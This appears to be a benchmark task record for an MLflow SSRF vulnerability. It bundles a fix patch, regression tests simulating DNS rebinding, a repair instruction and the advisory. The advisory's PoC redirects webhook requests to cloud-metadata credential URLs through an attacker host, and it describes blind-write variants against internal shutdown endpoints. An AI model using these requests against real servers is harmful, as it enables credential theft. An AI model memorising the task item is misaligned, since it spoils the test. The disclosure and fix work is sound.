@@ -1,0 +1,267 @@
+{
+  "id": "PYSEC-2026-3687",
+  "aliases": [
+    "BIT-mlflow-2026-64849",
+    "CVE-2026-64849",
+    "GHSA-7gwp-5pfp-969j"
+  ],
+  "cwes": [
+    "unknown"
+  ],
+  "severity": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:L/A:N",
+  "package": "mlflow",
+  "repo": {
+    "owner": "mlflow",
+    "name": "mlflow",
+    "url": "https://github.com/mlflow/mlflow"
+  },
+  "base_commit": "3e6c1b1af5d2b884b9152ca4df23684bb2cfccbb",
+  "fix_commit": "ba949522477cbd5915aa55d29b0cfad7d5ddf939",
+  "python_requires": ">=3.10",
+  "changed_source_files": [
+    "mlflow/webhooks/delivery.py",
+    "mlflow/webhooks/ssrf.py"
+  ],
+  "changed_test_files": [
+    "tests/webhooks/test_ssrf.py"
+  ],
+  "source_patch": "diff --git a/mlflow/webhooks/delivery.py b/mlflow/webhooks/delivery.py\nindex ac945f3..3dfebf3 100644\n--- a/mlflow/webhooks/delivery.py\n+++ b/mlflow/webhooks/delivery.py\n@@ -20,7 +20,6 @@ import requests\n import urllib3\n from cachetools import TTLCache\n from packaging.version import Version\n-from requests.adapters import HTTPAdapter\n from urllib3.util.retry import Retry\n \n from mlflow.entities.webhook import Webhook, WebhookEvent, WebhookTestResult\n@@ -40,6 +39,7 @@ from mlflow.webhooks.constants import (\n     WEBHOOK_SIGNATURE_VERSION,\n     WEBHOOK_TIMESTAMP_HEADER,\n )\n+from mlflow.webhooks.ssrf import SSRFProtectedHTTPAdapter\n from mlflow.webhooks.types import (\n     WebhookPayload,\n     get_example_payload_for_event,\n@@ -88,8 +88,14 @@ def _create_webhook_session() -> requests.Session:\n         **extra_kwargs,\n     )\n \n-    adapter = HTTPAdapter(max_retries=retry_strategy)\n+    # SSRF-protected adapter validates each connection's peer IP is public at\n+    # connect time, closing the DNS-rebinding TOCTOU gap between\n+    # _validate_webhook_url (resolve + check) and the actual request (re-resolve).\n+    adapter = SSRFProtectedHTTPAdapter(max_retries=retry_strategy)\n     session = requests.Session()\n+    # Disable env proxy handling: a proxy would make the validated peer the\n+    # proxy rather than the webhook destination, bypassing the SSRF check.\n+    session.trust_env = False\n     session.mount(\"http://\", adapter)\n     session.mount(\"https://\", adapter)\n \ndiff --git a/mlflow/webhooks/ssrf.py b/mlflow/webhooks/ssrf.py\nnew file mode 100644\nindex 0000000..f5133aa\n--- /dev/null\n+++ b/mlflow/webhooks/ssrf.py\n@@ -0,0 +1,144 @@\n+\"\"\"Connection-time SSRF protection for outbound webhook delivery.\n+\n+``_validate_webhook_url`` resolves the webhook hostname and checks that every\n+resolved IP is public, but it discards the resolved IP and the subsequent\n+``requests.post`` re-resolves the hostname independently. That TOCTOU gap lets a\n+DNS-rebinding attacker return a public IP during validation and a private or\n+link-local IP (e.g. ``169.254.169.254``) at request time, reaching cloud\n+metadata or internal services.\n+\n+The pieces below close the gap by validating the peer IP of the *actual\n+connected socket* immediately after ``connect()`` returns, before any TLS\n+handshake or HTTP data is exchanged. There is no second DNS resolution between\n+the check and the request, so rebinding has nothing to exploit. Because the TLS\n+handshake still runs against the original hostname, certificate validation is\n+unaffected (unlike pinning the URL to a resolved IP).\n+\n+Everything here is scoped to the webhook delivery session via\n+``SSRFProtectedHTTPAdapter`` so it never alters urllib3 behavior process-wide.\n+\"\"\"\n+\n+import ipaddress\n+import socket\n+\n+from requests.adapters import DEFAULT_POOLBLOCK, HTTPAdapter\n+from urllib3.connection import HTTPConnection, HTTPSConnection\n+from urllib3.connectionpool import HTTPConnectionPool, HTTPSConnectionPool\n+from urllib3.poolmanager import PoolManager, ProxyManager\n+\n+from mlflow.environment_variables import _MLFLOW_WEBHOOK_ALLOW_PRIVATE_IPS\n+\n+\n+class SSRFProtectionError(Exception):\n+    \"\"\"Raised when a webhook connection resolves to a non-public IP address.\n+\n+    Not a urllib3 exception type, so it is never retried and propagates\n+    immediately: the delivery fails closed.\n+    \"\"\"\n+\n+\n+def _assert_public_peer(sock: socket.socket) -> None:\n+    if _MLFLOW_WEBHOOK_ALLOW_PRIVATE_IPS.get():\n+        return\n+\n+    # getpeername() returns (host, port, ...) for both IPv4 and IPv6 sockets.\n+    # It can raise OSError (e.g. ENOTCONN) on an unconnected socket; fail closed.\n+    try:\n+        peer_ip = sock.getpeername()[0]\n+    except OSError as e:\n+        sock.close()\n+        raise SSRFProtectionError(\n+            f\"Could not determine webhook connection peer address: {e}\"\n+        ) from e\n+    try:\n+        ip = ipaddress.ip_address(peer_ip)\n+    except ValueError as e:\n+        sock.close()\n+        raise SSRFProtectionError(\n+            f\"Webhook connection resolved to an invalid IP address: {peer_ip!r}\"\n+        ) from e\n+\n+    if not ip.is_global:\n+        sock.close()\n+        raise SSRFProtectionError(\n+            f\"Webhook connection blocked: {ip} is not a public IP address. \"\n+            \"This may indicate a DNS rebinding attempt.\"\n+        )\n+\n+\n+class _SSRFProtectedHTTPConnection(HTTPConnection):\n+    def _new_conn(self) -> socket.socket:\n+        sock = super()._new_conn()\n+        _assert_public_peer(sock)\n+        return sock\n+\n+\n+class _SSRFProtectedHTTPSConnection(HTTPSConnection):\n+    def _new_conn(self) -> socket.socket:\n+        # HTTPSConnection inherits _new_conn from HTTPConnection: it returns the\n+        # raw TCP socket before the TLS handshake, so the IP check runs pre-TLS.\n+        sock = super()._new_conn()\n+        _assert_public_peer(sock)\n+        return sock\n+\n+\n+class _SSRFProtectedHTTPConnectionPool(HTTPConnectionPool):\n+    ConnectionCls = _SSRFProtectedHTTPConnection\n+\n+\n+class _SSRFProtectedHTTPSConnectionPool(HTTPSConnectionPool):\n+    ConnectionCls = _SSRFProtectedHTTPSConnection\n+\n+\n+# Instance-local override installed on any (Pool|Proxy)Manager below, so only\n+# pools created by these managers get the SSRF-protected connection classes.\n+_SSRF_POOL_CLASSES = {\n+    \"http\": _SSRFProtectedHTTPConnectionPool,\n+    \"https\": _SSRFProtectedHTTPSConnectionPool,\n+}\n+\n+\n+class _SSRFProtectedPoolManager(PoolManager):\n+    def __init__(self, *args, **kwargs) -> None:\n+        super().__init__(*args, **kwargs)\n+        self.pool_classes_by_scheme = _SSRF_POOL_CLASSES\n+\n+\n+class _SSRFProtectedProxyManager(ProxyManager):\n+    def __init__(self, *args, **kwargs) -> None:\n+        super().__init__(*args, **kwargs)\n+        self.pool_classes_by_scheme = _SSRF_POOL_CLASSES\n+\n+\n+class SSRFProtectedHTTPAdapter(HTTPAdapter):\n+    \"\"\"``HTTPAdapter`` that validates each connection's peer IP is public.\n+\n+    Both the direct pool manager and the proxy manager use SSRF-protected pools,\n+    so the peer-IP check runs whether or not a proxy is configured.\n+    \"\"\"\n+\n+    def init_poolmanager(\n+        self, connections, maxsize, block=DEFAULT_POOLBLOCK, **pool_kwargs\n+    ) -> None:\n+        self._pool_connections = connections\n+        self._pool_maxsize = maxsize\n+        self._pool_block = block\n+        self.poolmanager = _SSRFProtectedPoolManager(\n+            num_pools=connections,\n+            maxsize=maxsize,\n+            block=block,\n+            **pool_kwargs,\n+        )\n+\n+    def proxy_manager_for(self, proxy, **proxy_kwargs):\n+        if proxy not in self.proxy_manager:\n+            proxy_headers = self.proxy_headers(proxy)\n+            self.proxy_manager[proxy] = _SSRFProtectedProxyManager(\n+                proxy,\n+                proxy_headers=proxy_headers,\n+                num_pools=self._pool_connections,\n+                maxsize=self._pool_maxsize,\n+                block=self._pool_block,\n+                **proxy_kwargs,\n+            )\n+        return self.proxy_manager[proxy]\n",
+  "test_patch": "diff --git a/tests/webhooks/test_ssrf.py b/tests/webhooks/test_ssrf.py\nnew file mode 100644\nindex 0000000..019a6a0\n--- /dev/null\n+++ b/tests/webhooks/test_ssrf.py\n@@ -0,0 +1,131 @@\n+import http.server\n+import socket\n+import threading\n+from collections.abc import Iterator\n+from unittest import mock\n+\n+import pytest\n+import requests\n+from urllib3.util.retry import Retry\n+\n+from mlflow.webhooks.delivery import _create_webhook_session\n+from mlflow.webhooks.ssrf import SSRFProtectedHTTPAdapter, SSRFProtectionError\n+\n+\n+@pytest.fixture\n+def loopback_server() -> Iterator[int]:\n+    \"\"\"A real HTTP server on loopback, standing in for an internal/metadata endpoint.\"\"\"\n+\n+    class Handler(http.server.BaseHTTPRequestHandler):\n+        def do_GET(self):\n+            self.send_response(200)\n+            self.end_headers()\n+            self.wfile.write(b\"SECRET\")\n+\n+        def log_message(self, *args):\n+            pass\n+\n+    server = http.server.HTTPServer((\"127.0.0.1\", 0), Handler)\n+    port = server.server_address[1]\n+    thread = threading.Thread(target=server.serve_forever, name=\"ssrf-test-loopback\", daemon=True)\n+    thread.start()\n+    try:\n+        yield port\n+    finally:\n+        server.shutdown()\n+\n+\n+def _rebind_getaddrinfo(rebind_host: str, target_host: str, target_port: int):\n+    \"\"\"getaddrinfo that resolves rebind_host to (target_host, target_port).\"\"\"\n+    orig = socket.getaddrinfo\n+\n+    def resolver(host, port, *args, **kwargs):\n+        if host == rebind_host:\n+            return orig(target_host, target_port, *args, **kwargs)\n+        return orig(host, port, *args, **kwargs)\n+\n+    return resolver\n+\n+\n+def test_webhook_session_uses_ssrf_protected_adapter():\n+    session = _create_webhook_session()\n+    for scheme in (\"http://\", \"https://\"):\n+        adapter = session.get_adapter(f\"{scheme}example.com\")\n+        assert type(adapter).__name__ == \"SSRFProtectedHTTPAdapter\"\n+\n+\n+def test_webhook_session_ignores_env_proxy(loopback_server: int, monkeypatch: pytest.MonkeyPatch):\n+    # With trust_env left on, an HTTP_PROXY env var would route the request\n+    # through the proxy, making the validated peer the proxy (not the webhook\n+    # destination) and bypassing the SSRF check entirely. The session disables\n+    # env proxy handling, so the loopback \"proxy\" must never be reached.\n+    session = _create_webhook_session()\n+    assert session.trust_env is False\n+    monkeypatch.setenv(\"HTTP_PROXY\", f\"http://127.0.0.1:{loopback_server}\")\n+    resolver = _rebind_getaddrinfo(\"dest.example.com\", \"127.0.0.1\", loopback_server)\n+    with mock.patch.object(socket, \"getaddrinfo\", side_effect=resolver):\n+        # The real destination still resolves to loopback here, so the peer\n+        # check fires on the destination — proving the proxy was bypassed and\n+        # the destination IP is what gets validated.\n+        with pytest.raises(SSRFProtectionError, match=\"not a public IP\"):\n+            session.post(\"http://dest.example.com/hook\", timeout=10)\n+\n+\n+def test_dns_rebinding_to_loopback_is_blocked(loopback_server: int):\n+    session = _create_webhook_session()\n+    resolver = _rebind_getaddrinfo(\"evil.example.com\", \"127.0.0.1\", loopback_server)\n+    with mock.patch.object(socket, \"getaddrinfo\", side_effect=resolver):\n+        with pytest.raises(SSRFProtectionError, match=\"not a public IP\"):\n+            session.get(f\"http://evil.example.com:{loopback_server}/latest/meta-data/\", timeout=10)\n+\n+\n+def test_private_ip_connection_is_blocked_by_default(loopback_server: int):\n+    session = _create_webhook_session()\n+    with pytest.raises(SSRFProtectionError, match=\"not a public IP\"):\n+        session.get(f\"http://127.0.0.1:{loopback_server}/\", timeout=10)\n+\n+\n+def test_private_ip_allowed_when_env_var_set(loopback_server: int, monkeypatch: pytest.MonkeyPatch):\n+    monkeypatch.setenv(\"MLFLOW_WEBHOOK_ALLOW_PRIVATE_IPS\", \"true\")\n+    session = _create_webhook_session()\n+    response = session.get(f\"http://127.0.0.1:{loopback_server}/\", timeout=10)\n+    assert response.status_code == 200\n+\n+\n+def test_ssrf_error_is_not_retried(loopback_server: int):\n+    # SSRFProtectionError is not a urllib3 exception, so it propagates on the\n+    # first connection attempt rather than being retried. Use POST to exercise\n+    # the production retry config (allowed_methods=[\"POST\"]).\n+    session = _create_webhook_session()\n+    with mock.patch(\"mlflow.webhooks.ssrf.ipaddress.ip_address\") as mock_ip:\n+        mock_ip.return_value.is_global = False\n+        with pytest.raises(SSRFProtectionError, match=\"not a public IP\"):\n+            session.post(f\"http://127.0.0.1:{loopback_server}/\", timeout=10)\n+        # One check per connection attempt; no retry loop.\n+        mock_ip.assert_called_once()\n+\n+\n+def test_explicit_proxy_to_private_ip_is_blocked(loopback_server: int):\n+    # An explicitly configured proxy routes through proxy_manager_for, not the\n+    # direct pool manager. The adapter's proxy manager must also use protected\n+    # pools so the proxy endpoint's peer IP is validated.\n+    session = requests.Session()\n+    adapter = SSRFProtectedHTTPAdapter(max_retries=Retry(total=0))\n+    session.mount(\"http://\", adapter)\n+    session.mount(\"https://\", adapter)\n+    session.proxies = {\"http\": f\"http://127.0.0.1:{loopback_server}\"}\n+\n+    assert type(adapter.proxy_manager_for(f\"http://127.0.0.1:{loopback_server}\")).__name__ == (\n+        \"_SSRFProtectedProxyManager\"\n+    )\n+    with pytest.raises(SSRFProtectionError, match=\"not a public IP\"):\n+        session.post(\"http://example.com/hook\", timeout=10)\n+\n+\n+def test_getpeername_oserror_fails_closed(loopback_server: int):\n+    # If getpeername() raises OSError (e.g. ENOTCONN), the check must fail closed\n+    # with SSRFProtectionError rather than leak an uncaught OSError.\n+    session = _create_webhook_session()\n+    with mock.patch.object(socket.socket, \"getpeername\", side_effect=OSError(\"ENOTCONN\")):\n+        with pytest.raises(SSRFProtectionError, match=\"peer address\"):\n+            session.post(f\"http://127.0.0.1:{loopback_server}/\", timeout=10)\n",
+  "summary": "MLflow: Unauthenticated full-read SSRF in webhook delivery: _validate_webhook_url bypassed via unvalidated HTTP redirects (and DNS rebinding)",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `mlflow` has a security vulnerability (unknown). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tests.webhooks.test_ssrf::test_dns_rebinding_to_loopback_is_blocked",
+    "tests.webhooks.test_ssrf::test_explicit_proxy_to_private_ip_is_blocked",
+    "tests.webhooks.test_ssrf::test_getpeername_oserror_fails_closed",
+    "tests.webhooks.test_ssrf::test_private_ip_allowed_when_env_var_set",
+    "tests.webhooks.test_ssrf::test_private_ip_connection_is_blocked_by_default",
+    "tests.webhooks.test_ssrf::test_ssrf_error_is_not_retried",
+    "tests.webhooks.test_ssrf::test_webhook_session_ignores_env_proxy",
+    "tests.webhooks.test_ssrf::test_webhook_session_uses_ssrf_protected_adapter"
+  ],
+  "p2p_tests": [],
+  "test_files": [
+    "tests/webhooks/test_ssrf.py"
+  ],
+  "python": "3.10",
+  "n_before_pass": 0,
+  "n_after_pass": 8,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "aiohappyeyeballs==2.7.1",
+    "aiohttp==3.14.5",
+    "aiosignal==1.4.0",
+    "alembic==1.20.1",
+    "annotated-doc==0.0.6",
+    "annotated-types==0.8.0",
+    "anyio==4.16.0",
+    "async-timeout==5.0.1",
+    "attrs==26.1.0",
+    "backports.asyncio.runner==1.2.0",
+    "blinker==1.9.0",
+    "cachetools==7.3.1",
+    "certifi==2026.10.23",
+    "cffi==2.1.1",
+    "charset-normalizer==3.5.2",
+    "click==8.5.1",
+    "cloudpickle==3.1.2",
+    "contourpy==1.3.2",
+    "cryptography==48.0.1",
+    "cycler==0.12.1",
+    "databricks-sdk==0.166.0",
+    "docker==7.2.0",
+    "exceptiongroup==1.3.1",
+    "fastapi==0.162.5",
+    "Flask==3.1.3",
+    "flask-cors==6.0.5",
+    "fonttools==4.65.0",
+    "freezegun==1.5.5",
+    "frozenlist==1.8.0",
+    "gitdb==4.0.12",
+    "GitPython==3.2.1",
+    "google-auth==2.62.2",
+    "graphene==3.4.3",
+    "graphql-core==3.2.14",
+    "graphql-relay==3.2.0",
+    "greenlet==3.5.6",
+    "gunicorn==26.2.0",
+    "h11==0.16.0",
+    "huey==3.5.4",
+    "idna==3.20",
+    "importlib_metadata==9.0.1",
+    "iniconfig==2.3.1",
+    "itsdangerous==2.2.0",
+    "Jinja2==3.1.6",
+    "joblib==1.6.0",
+    "kiwisolver==1.5.1",
+    "Mako==1.4.3",
+    "MarkupSafe==3.0.4",
+    "matplotlib==3.10.9",
+    "mock==5.2.0",
+    "multidict==7.1.0",
+    "nose==1.3.7",
+    "numpy==2.2.6",
+    "opentelemetry-api==1.45.2",
+    "opentelemetry-proto==1.45.2",
+    "opentelemetry-sdk==1.45.2",
+    "opentelemetry-semantic-conventions==0.66b2",
+    "packaging==26.3",
+    "pandas==2.3.3",
+    "pillow==12.3.0",
+    "pip==23.0.1",
+    "pluggy==1.7.0",
+    "prettytable==3.18.0",
+    "propcache==0.5.4",
+    "protobuf==7.36.2",
+    "pyarrow==24.0.0",
+    "pyasn1==0.6.5",
+    "pyasn1_modules==0.4.2",
+    "pycparser==3.11",
+    "pydantic==2.14.3",
+    "pydantic_core==2.50.4",
+    "Pygments==2.21.0",
+    "pyparsing==3.3.3",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-mock==3.17.0",
+    "python-dateutil==2.9.0.post0",
+    "python-dotenv==1.2.4",
+    "pytz==2026.6",
+    "PyYAML==6.0.3",
+    "requests==2.34.2",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "scikit-learn==1.7.2",
+    "scipy==1.15.3",
+    "setuptools==79.0.1",
+    "six==1.17.0",
+    "skops==0.16.0",
+    "smmap==5.0.3",
+    "SQLAlchemy==2.0.57",
+    "sqlparse==0.6.1",
+    "starlette==1.7.0",
+    "threadpoolctl==3.8.0",
+    "tomli==2.5.0",
+    "typing-inspection==0.4.5",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.8.0",
+    "uvicorn==0.54.0",
+    "wcwidth==0.9.4",
+    "Werkzeug==3.1.9",
+    "wheel==0.46.3",
+    "yarl==1.25.1",
+    "zipp==4.1.2"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "PYSEC-2026-3687",
+      "summary": "MLflow: Unauthenticated full-read SSRF in webhook delivery: _validate_webhook_url bypassed via unvalidated HTTP redirects (and DNS rebinding)",
+      "details": "### Summary\nThe default MLflow Tracking Server (`mlflow server`, no authentication, default SQLite backend) exposes the model-registry webhooks API unauthenticated, including a synchronous `POST /api/2.0/mlflow/webhooks/{id}/test` endpoint that returns the upstream response status and body to the caller. The SSRF guard added in PR #20747 (`_validate_webhook_url`, shipped in 3.10.0) resolves the webhook hostname and rejects non-public IPs, but it is bypassable: delivery follows HTTP redirects (no `allow_redirects=False`) and never pins the validated IP. An attacker hosts a public HTTPS endpoint that passes the guard and returns `302 Location: http://169.254.169.254/...` (or `http://127.0.0.1:...`); MLflow follows it and never re-validates the redirect target. Because `/test` reflects the response body, this is an unauthenticated full-read SSRF on a default server.\n\n### Details\nThree facts combine:\n\n1. Webhook endpoints are unauthenticated on a default server. The only webhook authorization lives in the optional auth plugin (`mlflow/server/auth/__init__.py`, `WEBHOOK_BEFORE_REQUEST_HANDLERS`), which is not loaded by default.\n\n2. The guard validates but pins nothing — `mlflow/utils/validation.py` `_validate_webhook_url`:\n```python\nschemes = _MLFLOW_WEBHOOK_ALLOWED_SCHEMES.get()        # default [\"https\"]\nif parsed_url.scheme not in schemes: raise ...\nif not _MLFLOW_WEBHOOK_ALLOW_PRIVATE_IPS.get():        # default False\n    for addr_info in socket.getaddrinfo(hostname, None):\n        ip = ipaddress.ip_address(addr_info[4][0])\n        if not ip.is_global: raise ...                 # blocks RFC1918/loopback/link-local/metadata\n```\nThe resolved IP is never carried into the connection.\n\n3. Delivery follows redirects and re-resolves with no pinning — mlflow/webhooks/delivery.py:\n```python\ndef _create_webhook_session():\n    adapter = HTTPAdapter(max_retries=retry_strategy)  # retry only; no IP pinning\n    ...\ndef _send_webhook_request(webhook, payload, event, session):\n    _validate_webhook_url(webhook.url)                 # re-validates the ORIGINAL url only\n    return session.post(webhook.url, data=payload_bytes, headers=headers, timeout=timeout)\n    # no allow_redirects=False  -> 302 followed; redirect Location never re-validated\n```\ntest_webhook returns response_status and response_body to the caller.\nBypass vectors:\n\nRedirect-follow (reliable): attacker's allow-listed HTTPS host returns 302 to an internal/metadata URL; requests follows it.\nDNS rebinding (TOCTOU): getaddrinfo in the guard and the requests connect resolve independently with no pinning.\n\n### PoC\nAll requests are unauthenticated, sent to the MLflow tracking server (`{{TARGET}}`). The SSRF\nfetch is performed by the MLflow server itself; the internal response is reflected back in the\n`/test` response. `{{ATTACKER}}` is a host the researcher controls that resolves to a public IP\nand serves HTTPS with a valid certificate, returning a 302 redirect to an internal target.\n\nAttacker redirect server (on {{ATTACKER}}, valid TLS cert):\n    nginx:  location / { return 302 http://169.254.169.254/latest/meta-data/iam/security-credentials/; }\n\nStep 0 — negative control (proves the guard is active; the naive internal URL is rejected):\n\n    POST /api/2.0/mlflow/webhooks HTTP/1.1\n    Host: {{TARGET}}\n    Content-Type: application/json\n\n    {\"name\":\"neg\",\"url\":\"http://127.0.0.1:6379/\",\"events\":[{\"entity\":\"REGISTERED_MODEL\",\"action\":\"CREATED\"}]}\n\n    -> 400 {\"message\":\"Invalid webhook URL scheme: 'http'. Allowed schemes are: https.\"}\n    (an https://127.0.0.1/ variant is likewise rejected as a non-public IP)\n\n<img width=\"1154\" height=\"437\" alt=\"image\" src=\"https://github.com/user-attachments/assets/509f3a14-8774-4785-b99a-864f0b448019\" />\n\n\nStep 1 — create a webhook pointing at the attacker's public HTTPS host (passes _validate_webhook_url):\n\n    POST /api/2.0/mlflow/webhooks HTTP/1.1\n    Host: {{TARGET}}\n    Content-Type: application/json\n\n    {\"name\":\"poc\",\"url\":\"https://{{ATTACKER}}/innocent\",\"events\":[{\"entity\":\"REGISTERED_MODEL\",\"action\":\"CREATED\"}]}\n\n    -> 200 {\"webhook\":{\"webhook_id\":\"<WEBHOOK_ID>\", ... ,\"status\":\"ACTIVE\"}}\n\n<img width=\"1394\" height=\"520\" alt=\"image\" src=\"https://github.com/user-attachments/assets/9004705f-67e1-486f-a905-1f744eb3636d\" />\n\n\nStep 2 — fire it via the unauthenticated /test endpoint; the internal response body is returned:\n\n    POST /api/2.0/mlflow/webhooks/<WEBHOOK_ID>/test HTTP/1.1\n    Host: {{TARGET}}\n    Content-Type: application/json\n\n    {\"webhook_id\":\"<WEBHOOK_ID>\",\"event\":{\"entity\":\"REGISTERED_MODEL\",\"action\":\"CREATED\"}}\n\n    -> 200 {\"result\":{\"success\":true,\"response_status\":200,\n            \"response_body\":\"<contents of http://169.254.169.254/latest/meta-data/... fetched by the server>\"}}\n\n<img width=\"1399\" height=\"453\" alt=\"image\" src=\"https://github.com/user-attachments/assets/1e5bb020-0855-4be8-a53b-e97daeabf1dc\" />\n\n\nConfirmed live against mlflow==3.13.0 (default sqlite server). With the attacker host redirecting\nto a local secret service, Step 2 returned:\n    \"response_body\":\"INTERNAL_SECRET=mlflow_ssrf_proof_7f3a91\\nrole=admin\\n\"\n\nFor convenience, the \"my secret data\" is saved in the same location.\n\n<img width=\"730\" height=\"208\" alt=\"image\" src=\"https://github.com/user-attachments/assets/680e1895-6d2e-4fd7-838f-c484561b6e5c\" />\n\n\n\nNotes:\n- Webhook `events` enum values must be UPPERCASE proto names (REGISTERED_MODEL, CREATED); lowercase\n  maps to ENTITY_UNSPECIFIED and 500s.\n- Default allowed scheme is https only; the first hop must be https, the redirect Location may be http.\n- Webhooks require a SQL store; the default `mlflow server` (sqlite:///mlflow.db) qualifies. No auth needed.\n\n- Credit / independent discovery: Originally reported privately by @freeman-bb via this advisory on 2026-06-12. The same vulnerability was independently discovered through code review and reported publicly by @AUTHENSOR in issue #24179 on 2026-06-26. Fixed in PR #24258. Discovery priority belongs to @freeman-bb; @AUTHENSOR is credited as an independent finder.\n\n### Impact\nAn unauthenticated attacker who can reach the tracking server makes the server issue HTTP requests to arbitrary internal/loopback/cloud-metadata endpoints and reads the responses via /test: cloud instance-metadata (e.g. AWS IMDS IAM credentials), internal-only admin services behind the network boundary, and internal port/host scanning. The event-driven delivery path gives the same SSRF blindly; /test makes it full-read. This is an incomplete fix of the PR #20747 guard, confirmed present on the latest release (3.13.0) and on master. Not a duplicate of CVE-2025-14279 (browser-side rebinding CSRF, CWE-352).\n\n### Fix\n\nFixed in https://github.com/mlflow/mlflow/pull/24258 (commit `ba94952247`), which adds connection-time SSRF protection (`SSRFProtectedHTTPAdapter`): the peer IP of each connected socket is validated against public-IP rules immediately after `connect()`, before any TLS/HTTP exchange. This covers the redirect targets as well (each redirect opens a new connection through the protected pool), closing both the 302-read and 307/308-write variants and the DNS-rebinding TOCTOU.\n\n### Redirect variants\n\nThe same missing re-validation enables two distinct primitives depending on the redirect status code:\n\n- **302 (read):** the redirect target is fetched with GET and, because `POST /api/2.0/mlflow/webhooks/{id}/test` reflects the upstream response body (`WebhookTestResult.response_body`), the attacker reads arbitrary internal HTTP responses (cloud metadata, internal services).\n- **307 / 308 (blind write):** these preserve the original POST method and body, so the attacker can POST attacker-controlled payloads into private-network management endpoints that act on POST (e.g. Docker daemon `/stop`, Elasticsearch `/_close`, Spring Boot Actuator `/shutdown`).\n\nNeither requires authentication on a default OSS server.\n\nThen add a fix reference near the top or in a \"Remediation\" note:",
+      "aliases": [
+        "BIT-mlflow-2026-64849",
+        "CVE-2026-64849",
+        "GHSA-7gwp-5pfp-969j"
+      ],
+      "published": "2026-08-19T11:56:27.173497Z",
+      "modified": "2026-08-21T08:40:32.349552541Z",
+      "severity": null,
+      "cwe_ids": [],
+      "affected": [
+        {
+          "package": "mlflow",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "3.15.0"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/mlflow/mlflow/security/advisories/GHSA-7gwp-5pfp-969j"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/mlflow/mlflow/issues/24179"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/mlflow/mlflow/pull/24258"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/mlflow/mlflow/commit/ba949522477cbd5915aa55d29b0cfad7d5ddf939"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/mlflow/mlflow"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/mlflow/mlflow/releases/tag/v3.15.0"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://pypi.org/project/mlflow"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://github.com/advisories/GHSA-7gwp-5pfp-969j"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-64849"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/PYSEC-2026-3687",
+      "related_advisories": [
+        {
+          "id": "GHSA-7gwp-5pfp-969j",
+          "summary": "MLflow: Unauthenticated full-read SSRF in webhook delivery: _validate_webhook_url bypassed via unvalidated HTTP redirects (and DNS rebinding)",
+          "details": "### Summary\nThe default MLflow Tracking Server (`mlflow server`, no authentication, default SQLite backend) exposes the model-registry webhooks API unauthenticated, including a synchronous `POST /api/2.0/mlflow/webhooks/{id}/test` endpoint that returns the upstream response status and body to the caller. The SSRF guard added in PR #20747 (`_validate_webhook_url`, shipped in 3.10.0) resolves the webhook hostname and rejects non-public IPs, but it is bypassable: delivery follows HTTP redirects (no `allow_redirects=False`) and never pins the validated IP. An attacker hosts a public HTTPS endpoint that passes the guard and returns `302 Location: http://169.254.169.254/...` (or `http://127.0.0.1:...`); MLflow follows it and never re-validates the redirect target. Because `/test` reflects the response body, this is an unauthenticated full-read SSRF on a default server.\n\n### Details\nThree facts combine:\n\n1. Webhook endpoints are unauthenticated on a default server. The only webhook authorization lives in the optional auth plugin (`mlflow/server/auth/__init__.py`, `WEBHOOK_BEFORE_REQUEST_HANDLERS`), which is not loaded by default.\n\n2. The guard validates but pins nothing — `mlflow/utils/validation.py` `_validate_webhook_url`:\n```python\nschemes = _MLFLOW_WEBHOOK_ALLOWED_SCHEMES.get()        # default [\"https\"]\nif parsed_url.scheme not in schemes: raise ...\nif not _MLFLOW_WEBHOOK_ALLOW_PRIVATE_IPS.get():        # default False\n    for addr_info in socket.getaddrinfo(hostname, None):\n        ip = ipaddress.ip_address(addr_info[4][0])\n        if not ip.is_global: raise ...                 # blocks RFC1918/loopback/link-local/metadata\n```\nThe resolved IP is never carried into the connection.\n\n3. Delivery follows redirects and re-resolves with no pinning — mlflow/webhooks/delivery.py:\n```python\ndef _create_webhook_session():\n    adapter = HTTPAdapter(max_retries=retry_strategy)  # retry only; no IP pinning\n    ...\ndef _send_webhook_request(webhook, payload, event, session):\n    _validate_webhook_url(webhook.url)                 # re-validates the ORIGINAL url only\n    return session.post(webhook.url, data=payload_bytes, headers=headers, timeout=timeout)\n    # no allow_redirects=False  -> 302 followed; redirect Location never re-validated\n```\ntest_webhook returns response_status and response_body to the caller.\nBypass vectors:\n\nRedirect-follow (reliable): attacker's allow-listed HTTPS host returns 302 to an internal/metadata URL; requests follows it.\nDNS rebinding (TOCTOU): getaddrinfo in the guard and the requests connect resolve independently with no pinning.\n\n### PoC\nAll requests are unauthenticated, sent to the MLflow tracking server (`{{TARGET}}`). The SSRF\nfetch is performed by the MLflow server itself; the internal response is reflected back in the\n`/test` response. `{{ATTACKER}}` is a host the researcher controls that resolves to a public IP\nand serves HTTPS with a valid certificate, returning a 302 redirect to an internal target.\n\nAttacker redirect server (on {{ATTACKER}}, valid TLS cert):\n    nginx:  location / { return 302 http://169.254.169.254/latest/meta-data/iam/security-credentials/; }\n\nStep 0 — negative control (proves the guard is active; the naive internal URL is rejected):\n\n    POST /api/2.0/mlflow/webhooks HTTP/1.1\n    Host: {{TARGET}}\n    Content-Type: application/json\n\n    